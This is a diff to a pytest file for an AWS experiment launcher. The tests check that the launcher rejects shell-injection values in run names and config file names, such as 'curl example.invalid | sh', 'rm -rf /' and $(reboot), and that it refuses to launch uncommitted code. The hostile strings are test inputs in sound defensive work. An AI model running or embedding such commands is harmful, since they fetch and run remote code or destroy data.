@@ -3,6 +3,7 @@
 import ast
 import importlib.util
 import os
+import re
 import pytest
 
 ROOT = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
@@ -68,3 +69,60 @@ def test_launcher_rejects_bad_arguments():
         ls.main(["--stage", "1", "--dry-run"])                           # stage 1 needs its configs
     with pytest.raises(SystemExit):
         ls.main(["--stage", "2", "--run", "a b; rm -rf /", "--dry-run"])  # the run name goes into a shell script
+
+
+def test_launcher_rejects_a_configs_name_that_is_not_a_plain_file_name():
+    # the configs file's base name is written into the boot script, which runs as root on the instance
+    ls = _launcher()
+    for bad in ("cfg; curl example.invalid | sh.json", "my configs.json", "$(reboot).json", "`reboot`.json",
+                "-rf.json", "a&b.json"):
+        with pytest.raises(SystemExit):
+            ls.main(["--stage", "1", "--configs", bad, "--run", "ok", "--dry-run"])
+    assert ls.main(["--stage", "1", "--configs", "some dir/stage1_configs-b.v2.json", "--run", "ok", "--dry-run"]) == 0
+
+
+COMMIT = "0123456789abcdef0123456789abcdef01234567"
+
+
+def test_launch_stamps_the_code_version_and_refuses_uncommitted_code(monkeypatch):
+    # every row names the commit that produced it; a launch from uncommitted code would make that name
+    # meaningless, so it is refused unless asked for. Nothing here reaches AWS: subprocess.run is replaced.
+    ls = _launcher()
+    calls = []
+
+    class Done:
+        returncode = 0; stdout = "i-0123456789abcdef0\n"; stderr = ""
+
+    def fake_run(cmd, **kw):
+        entry = {"cmd": list(cmd)}
+        if cmd[:3] == ["aws", "s3", "cp"] and cmd[4].endswith("/CODE_VERSION"):
+            with open(cmd[3], encoding="utf-8") as f:
+                entry["text"] = f.read()
+        calls.append(entry)
+        return Done()
+
+    monkeypatch.setattr(ls.subprocess, "run", fake_run)
+    monkeypatch.setattr(ls, "code_version", lambda: COMMIT + "+dirty")
+    with pytest.raises(SystemExit, match="not a clean commit"):
+        ls.main(["--stage", "2", "--run", "t"])
+    assert calls == []                                    # refused before anything was uploaded or launched
+    monkeypatch.setattr(ls, "code_version", lambda: "unknown")
+    with pytest.raises(SystemExit, match="not a clean commit"):
+        ls.main(["--stage", "2", "--run", "t"])
+    monkeypatch.setattr(ls, "code_version", lambda: COMMIT)
+    assert ls.main(["--stage", "2", "--run", "t"]) == 0
+    stamps = [c for c in calls if "text" in c]
+    assert len(stamps) == 1 and stamps[0]["text"].strip() == COMMIT
+    assert stamps[0]["cmd"][4] == f"s3://{ls.BUCKET}/{ls.PREFIX}/code/t/CODE_VERSION"
+    assert sum(c["cmd"][:3] == ["aws", "ec2", "run-instances"] for c in calls) == 1
+    calls.clear()
+    monkeypatch.setattr(ls, "code_version", lambda: COMMIT + "+dirty")
+    assert ls.main(["--stage", "2", "--run", "t", "--allow-dirty"]) == 0
+    assert [c["text"].strip() for c in calls if "text" in c] == [COMMIT + "+dirty"]
+
+
+def test_launcher_and_driver_agree_on_the_code_version():
+    import experiment_c as ec
+    ls = _launcher()
+    assert ls.code_version() == ec.code_version()
+    assert re.fullmatch(r"[0-9a-f]{40}(\+dirty)?", ls.code_version())
